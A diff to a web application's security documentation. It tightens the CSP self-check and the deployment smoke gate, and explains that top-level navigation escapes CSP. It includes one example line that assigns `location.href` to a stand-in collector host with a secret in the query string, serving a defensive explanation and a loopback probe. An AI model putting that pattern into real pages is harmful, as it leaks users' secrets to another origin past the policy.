@@ -115,7 +115,9 @@ from `security/csp-policy.cjs` into `src/app/core/testing/csp-policy.generated.j
 served directive may use fewer sources than the canonical one, never a source the
 canonical policy lacks, and never a directive the canonical policy does not
 define, so `script-src 'unsafe-inline'`, a wildcard, or an added
-`script-src-attr` override all fail. On failure it paints a full-screen red panel
+`script-src-attr` override all fail. A directive that appears twice is rejected
+as well, because browsers keep one of the two and the reader cannot see which:
+`connect-src https://external.example; connect-src 'self'` refuses to start. On failure it paints a full-screen red panel
 and throws; if the self-check cannot read its own response headers at all, it
 paints the same panel instead of leaving a blank page. An isolated run served by
 any plain static server therefore fails loudly instead of looking isolated.
@@ -242,10 +244,14 @@ Measured results for the specific commit are in
 ## Release gate for a deployed build
 
 The header is only real if the host actually sends it. `npm run smoke:csp` is the
-deployment gate: it fetches a URL and fails when the document is missing the
-policy, when any directive differs from `security/csp-policy.cjs`, when any of
+deployment gate: it fetches a URL and fails when the response is not HTTP 200,
+when the content type is not `text/html`, when the body is not the application
+document (no `<app-root>`, or it looks like an error page), when the document is
+missing the policy, when any directive differs from `security/csp-policy.cjs`,
+when the `script-src-attr` handler hash does not match this build, when any of
 the common security headers is missing, or when the served policy contains
-`'unsafe-eval'` or a wildcard.
+`'unsafe-eval'` or a wildcard. A 404 or a 500 that happens to carry the right
+headers fails, which is the case that a header-only check cannot see.
 
 ```bash
 npm run build -- --configuration production
@@ -267,11 +273,17 @@ enforces the same thing at boot for its own environment.
 CSP governs what a document may *load* and *submit*, not where the browsing
 context may be *sent*. A script that assigns `location.href`, clicks a link or
 calls `window.open` can still navigate the page to another origin; Chrome does
-not implement `navigate-to`, and `form-action` covers form submissions only. So
-the earlier shorthand "the page cannot request anything" was too strong: what is
-true is that no subresource, frame, form submission, worker or scripted
-connection can leave the policy, and that a top-level navigation carries no
-application data by itself but does move the user's browser to another origin.
+not implement `navigate-to`, and `form-action` covers form submissions only.
+
+A navigation is not an empty gesture: the URL it goes to is chosen by the page,
+so a query string, a path segment or a fragment can carry whatever the script
+puts there. `location.href = 'https://collector.example/?d=' + encodeURIComponent(secret)`
+sends that value to the other origin with no fetch, no form and no connection the
+policy could see. That is data exfiltration, and no response-header CSP stops it.
+The earlier shorthand "the page cannot request anything" was wrong on this point:
+what is true is narrower, that no subresource, frame, form submission, worker or
+scripted connection can leave the policy, and that a top-level navigation is
+outside what the policy governs.
 
 That residual path is not something a response-header CSP can close today. The
 controls that do close it are outside the browser: the loopback-only network
@@ -282,7 +294,9 @@ as complete network egress isolation; see the section above.
 `npm run probe:navigation` is the controlled probe for this paragraph. It serves a
 page under the real isolated policy, has the page request an image from a
 listener on another origin and then navigate to that listener, and prints which
-one arrived. It passes only when the image was blocked and the navigation
+one arrived. The values it carries are synthetic markers written for the probe
+(`NAVPROBEIMG`, `NAVPROBENAV`) against a listener on 127.0.0.1; no real data, no
+real host, and nothing that would be worth exfiltrating is involved. It passes only when the image was blocked and the navigation
 arrived; if the navigation is ever blocked, the probe fails and this section is
 wrong. Measured result on this commit is in
 [egress-evidence.md](egress-evidence.md).
